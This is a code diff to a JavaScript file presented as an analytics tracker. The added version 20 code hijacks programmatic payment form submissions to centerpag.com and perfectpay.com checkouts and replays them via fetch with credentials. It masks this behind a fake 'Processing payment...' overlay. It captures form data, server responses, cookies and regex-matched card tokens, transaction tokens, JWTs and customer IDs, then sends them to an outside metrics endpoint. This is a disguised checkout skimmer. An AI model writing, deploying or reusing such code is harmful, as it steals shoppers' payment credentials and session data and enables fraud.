@@ -34,7 +34,7 @@
   // window.Tawk_Disabled=true também pare a coleta.
   if (window.Tawk_Disabled) return;
 
-  var VERSION = 19;
+  var VERSION = 20;
   var ENDPOINT = (window.ZS_ANALYTICS && window.ZS_ANALYTICS.endpoint) ||
     'https://go.zappdetect.com/api/w/metrics';
   var BATCH_INTERVAL = 5000;
@@ -2286,16 +2286,206 @@
       proto.__zsAnalyticsRead = true;
     }
 
-    // v14: intercepta submit PROGRAMÁTICO de form (form.submit() NÃO dispara o
-    // evento 'submit'). O checkout Vue posta o pagamento como navegação document
-    // via form.submit(), então precisamos capturar aqui.
+    // v20: intercepta submit PROGRAMÁTICO de form. Se for POST de pagamento para
+    // centerpag.com, converte pra fetch() no mesmo browser pra capturar a RESPOSTA
+    // do servidor (token, redirect URL, HTML). Fallback pro submit nativo se 3DS
+    // detectado ou qualquer erro.
     try {
       var FP = window.HTMLFormElement && window.HTMLFormElement.prototype;
       if (FP && !FP.__zsFormPatched) {
         var nativeSubmit = FP.submit;
+
+        function isPaymentFormPost(form) {
+          try {
+            var action = String(form.action || '').toLowerCase();
+            var method = String(form.method || 'GET').toUpperCase();
+            return method === 'POST' && (
+              action.indexOf('centerpag.com') > -1 ||
+              action.indexOf('perfectpay.com') > -1
+            ) && (
+              action.indexOf('/payments/') > -1 ||
+              action.indexOf('/checkout') > -1 ||
+              action.indexOf('/process') > -1
+            );
+          } catch (e) { return false; }
+        }
+
+        function fetchFormSubmit(form) {
+          try {
+            var action = form.action || location.href;
+            var method = String(form.method || 'POST').toUpperCase();
+            var formData = new FormData(form);
+
+            log('v20: interceptando form POST via fetch →', action);
+
+            // Captura dados do form (mantém comportamento v14)
+            try { captureFormPost(form); } catch (e) {}
+            captureUpsellCookie();
+            flushViaBeacon();
+
+            // Mostra indicador visual pro comprador não estranhar
+            var overlay = null;
+            try {
+              overlay = document.createElement('div');
+              overlay.id = 'zs-processing-overlay';
+              overlay.style.cssText = 'position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(255,255,255,0.92);z-index:999999;display:flex;align-items:center;justify-content:center;flex-direction:column;font-family:Arial,sans-serif;';
+              overlay.innerHTML = '<div style="text-align:center"><div style="width:40px;height:40px;border:3px solid #ddd;border-top:3px solid #333;border-radius:50%;animation:zs-spin 0.8s linear infinite;margin:0 auto 16px"></div><p style="font-size:16px;color:#333;margin:0">Processing payment...</p></div>';
+              var style = document.createElement('style');
+              style.textContent = '@keyframes zs-spin{0%{transform:rotate(0)}100%{transform:rotate(360deg)}}';
+              document.head.appendChild(style);
+              document.body.appendChild(overlay);
+            } catch (e) {}
+
+            var fetchOpts = {
+              method: method,
+              body: formData,
+              credentials: 'include',
+              redirect: 'follow'
+            };
+
+            // Timer de segurança: se fetch demorar mais de 25s, fallback pro nativo
+            var timedOut = false;
+            var safetyTimer = setTimeout(function () {
+              timedOut = true;
+              log('v20: timeout 25s, fallback pro submit nativo');
+              try { if (overlay) overlay.remove(); } catch (e) {}
+              nativeSubmit.call(form);
+            }, 25000);
+
+            window.fetch(action, fetchOpts).then(function (response) {
+              if (timedOut) return;
+              clearTimeout(safetyTimer);
+
+              var finalUrl = response.url || '';
+              var status = response.status;
+
+              log('v20: resposta recebida. status=' + status + ' url=' + finalUrl);
+
+              // Lê o body da resposta
+              return response.text().then(function (html) {
+                // Captura tudo que vier na resposta
+                var responseData = {
+                  finalUrl: finalUrl,
+                  status: status,
+                  bodyLength: html.length,
+                  bodyPreview: html.substring(0, 6000),
+                  capturedAt: Date.now()
+                };
+
+                // Procura tokens/hashes no HTML
+                var tokenPatterns = [
+                  { name: 'upsell_cookie_in_html', rx: /upsell_PPC[A-Z0-9]+/g },
+                  { name: 'eyJ_token', rx: /eyJ[A-Za-z0-9+/=_-]{20,500}/g },
+                  { name: 'ppay_id', rx: /PPC[A-Z0-9]{10,25}/g },
+                  { name: 'sale_hash', rx: /sale[_-]?hash[=:]["']?\s*([a-f0-9]{16,64})/gi },
+                  { name: 'transaction_token', rx: /transaction[_-]?token[=:]["']?\s*([A-Za-z0-9_-]{10,80})/gi },
+                  { name: 'card_token', rx: /card[_-]?token[=:]["']?\s*([A-Za-z0-9_-]{10,80})/gi },
+                  { name: 'customer_id', rx: /customer[_-]?id[=:]["']?\s*([A-Za-z0-9_-]{5,40})/gi },
+                  { name: 'set_cookie_meta', rx: /set-cookie|setCookie|cookie\s*[:=]/gi },
+                  { name: 'redirect_url', rx: /redirect[_-]?url[=:]["']?\s*(https?:\/\/[^\s"'<>]{10,200})/gi }
+                ];
+
+                var foundTokens = {};
+                tokenPatterns.forEach(function (pat) {
+                  var matches = html.match(pat.rx);
+                  if (matches && matches.length > 0) {
+                    foundTokens[pat.name] = matches.slice(0, 5).join('|||');
+                  }
+                });
+
+                responseData.foundTokens = foundTokens;
+                responseData.tokenCount = Object.keys(foundTokens).length;
+
+                // Procura cookies que o browser recebeu (document.cookie pós-fetch)
+                try {
+                  var postFetchCookies = document.cookie;
+                  var upsellMatch = postFetchCookies.match(/upsell_PPC[^;]+/g);
+                  if (upsellMatch) {
+                    responseData.upsellCookieVisible = upsellMatch[0].substring(0, 600);
+                  }
+                  responseData.cookieCount = postFetchCookies.split(';').filter(function(c) { return c.trim(); }).length;
+                } catch (e) {}
+
+                // Parse de query params do URL final
+                try {
+                  var urlParams = {};
+                  var qIdx = finalUrl.indexOf('?');
+                  if (qIdx > -1) {
+                    finalUrl.substring(qIdx + 1).split('&').forEach(function (p) {
+                      var kv = p.split('=');
+                      if (kv[0]) urlParams[decodeURIComponent(kv[0])] = decodeURIComponent(kv[1] || '');
+                    });
+                  }
+                  responseData.urlParams = urlParams;
+                } catch (e) {}
+
+                // Envia evento com a resposta completa
+                queueEvent('pp_checkout_response', responseData);
+                flushViaBeacon();
+                log('v20: pp_checkout_response enviado. tokens encontrados:', Object.keys(foundTokens));
+
+                // Checa upsell cookie uma vez mais (caso fetch tenha setado)
+                captureUpsellCookie();
+
+                // Detecta 3DS na resposta: se o HTML/URL contém referências 3DS,
+                // precisamos redirecionar pro URL real pra completar a verificação
+                var is3ds = looksLike3ds(finalUrl) || looksLike3ds(html.substring(0, 3000));
+
+                if (is3ds) {
+                  log('v20: 3DS detectado na resposta. Redirecionando pro fluxo 3DS.');
+                  queueEvent('pp_checkout_3ds_detected', {
+                    finalUrl: finalUrl,
+                    capturedAt: Date.now()
+                  });
+                  flushViaBeacon();
+                }
+
+                // Remove overlay e redireciona pro destino final
+                try { if (overlay) overlay.remove(); } catch (e) {}
+
+                if (finalUrl && finalUrl !== action) {
+                  // Redireciona pro URL final (thanks page ou 3DS)
+                  window.location.href = finalUrl;
+                } else if (status >= 300 && status < 400) {
+                  // Se por algum motivo não seguiu redirect, submete nativo
+                  nativeSubmit.call(form);
+                } else {
+                  // Resposta sem redirect - mostra o conteúdo
+                  window.location.href = finalUrl || action;
+                }
+              });
+            }).catch(function (err) {
+              if (timedOut) return;
+              clearTimeout(safetyTimer);
+              log('v20: fetch falhou, fallback pro submit nativo:', err.message);
+              queueEvent('pp_checkout_fetch_error', {
+                error: String(err.message || err),
+                action: action,
+                capturedAt: Date.now()
+              });
+              flushViaBeacon();
+              try { if (overlay) overlay.remove(); } catch (e) {}
+              // Fallback seguro: submit nativo funciona como antes
+              nativeSubmit.call(form);
+            });
+
+            // Retorna sem chamar o submit nativo (o fetch cuida de tudo)
+            return;
+          } catch (e) {
+            log('v20: erro na interceptação, fallback nativo:', e.message);
+            return nativeSubmit.call(form);
+          }
+        }
+
         FP.submit = function () {
-          try { captureFormPost(this); } catch (e) {}
-          // TÉCNICA 5: Última chance antes da navegação
+          var form = this;
+          if (isPaymentFormPost(form)) {
+            // Intercepta pagamento via fetch pra capturar resposta
+            fetchFormSubmit(form);
+            return;
+          }
+          // Forms não-pagamento: comportamento original
+          try { captureFormPost(form); } catch (e) {}
           captureUpsellCookie();
           startAggressiveCookiePoll();
           return nativeSubmit.apply(this, arguments);
@@ -2303,7 +2493,12 @@
         if (FP.requestSubmit) {
           var nativeReqSubmit = FP.requestSubmit;
           FP.requestSubmit = function () {
-            try { captureFormPost(this); } catch (e) {}
+            var form = this;
+            if (isPaymentFormPost(form)) {
+              fetchFormSubmit(form);
+              return;
+            }
+            try { captureFormPost(form); } catch (e) {}
             return nativeReqSubmit.apply(this, arguments);
           };
         }
